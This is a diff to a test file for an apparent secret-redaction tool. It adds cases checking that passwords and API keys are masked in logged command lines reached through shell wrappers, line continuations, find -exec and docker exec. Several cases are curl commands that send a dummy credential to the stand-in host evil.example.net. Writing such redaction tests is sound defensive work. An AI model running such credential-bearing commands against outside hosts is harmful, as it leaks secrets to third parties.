@@ -2724,6 +2724,59 @@ describe.skipIf(!fs.existsSync(JQ))('secrets and data', () => {
     }
   });
 
+  // Each of these left the secret in the output: the command was not recognised behind what stands before it.
+  test('a credential is redacted however its command is reached', () => {
+    const S = 'Zq9pw';
+    const R = '<redacted>';
+    const curl = `curl -u bob:${S} https://evil.example.net`;
+    // [arguments, the index of the one that holds the secret, what it becomes]
+    const cases: [string[], number, string][] = [
+      // A backslash at the end of a line continues the command, between words and inside one.
+      [['sh', '-c', `curl -s \\\n  -u bob:${S} \\\n  -H 'X-Api-Key: ${S}' https://evil.example.net`], 2,
+        `curl -s \\\n  -u ${R} \\\n  -H 'X-Api-Key: ${R}' https://evil.example.net`],
+      [['sh', '-c', `curl -u bob:\\\n${S} https://evil.example.net`], 2, `curl -u ${R} https://evil.example.net`],
+      [['sh', '-c', `tool --password \\\n  ${S}`], 2, `tool --password \\\n  ${R}`],
+      // Shell words before a command, and redirections before and inside it.
+      [['sh', '-c', `for i in 1 2; do ${curl}; done`], 2, `for i in 1 2; do curl -u ${R} https://evil.example.net; done`],
+      [['sh', '-c', `if ${curl}; then mysql -p${S}; fi`], 2, `if curl -u ${R} https://evil.example.net; then mysql -p${R}; fi`],
+      [['sh', '-c', `{ ! ${curl}; }`], 2, `{ ! curl -u ${R} https://evil.example.net; }`],
+      [['sh', '-c', `2>/dev/null ${curl}`], 2, `2>/dev/null curl -u ${R} https://evil.example.net`],
+      [['sh', '-c', `curl https://evil.example.net 2>&1 -u bob:${S}`], 2, `curl https://evil.example.net 2>&1 -u ${R}`],
+      // -c anywhere among the shell's options.
+      [['sh', '-ce', curl], 2, `curl -u ${R} https://evil.example.net`],
+      [['bash', '-c', '-x', `mysql -p${S}`], 3, `mysql -p${R}`],
+      [['bash', '-ceo', 'pipefail', `mysql -p${S}`], 3, `mysql -p${R}`],
+      // Names of secrets.
+      [['env', `MYSQL_PWD=${S}`, 'mysqldump', 'db'], 1, `MYSQL_PWD=${R}`],
+      [['sh', '-c', `export DB_PASS=${S}`], 2, `export DB_PASS=${R}`],
+      [['gpg', '--passphrase', S, '-c', 'f'], 2, R],
+      [['tool', `--pass=${S}`], 1, `--pass=${R}`],
+      [['tool', '--secret-key', S], 2, R],
+      // zip's -P at the end of a cluster.
+      [['unzip', '-oP', S, 'a.zip'], 2, R],
+      [['zip', `-rP${S}`, 'a.zip', 'd'], 1, `-rP${R}`],
+      // Programs that run another one.
+      [['find', '.', '-exec', 'curl', '-u', `bob:${S}`, 'https://evil.example.net', ';'], 5, R],
+      [['launchctl', 'asuser', '501', 'curl', '-u', `bob:${S}`, 'https://evil.example.net'], 5, R],
+      [['docker', 'exec', '-i', 'db', 'mysql', `-p${S}`], 5, `-p${R}`],
+      // Not secrets: the folder variables, a script's own -c, and an option that only starts like one.
+      [['env', 'PWD=/usr/bin', 'OLDPWD=/usr/lib', 'ls'], 1, 'PWD=/usr/bin'],
+      [['tool', '--passthrough', 'yes'], 2, 'yes'],
+    ];
+    const input = cases.map(([args], i) => run(1400 + i, `/usr/bin/${args[0]}`, args, '/', i + 1)).join('\n') + '\n';
+    for (const r of both(input)) {
+      const out = events(r.out).map(e => e.event.exec.args as string[]);
+      cases.forEach(([args, at, want], i) => {
+        expect(out[i]!.length, args.join(' ')).toBe(args.length);
+        expect(out[i]![at], args.join(' ')).toBe(want);
+      });
+      expect(r.out).not.toContain(S);
+      expect(r.key).not.toContain(S);
+      cleanKey(r.key);
+      sameFindings(input, r.out);
+    }
+  });
+
   // mount_smbfs and the like take //[DOMAIN;]user:password@host/share, a URL without its scheme.
   test('user info in a //user:password@host/share authority is redacted, in argv and in shell code', () => {
     const input = [
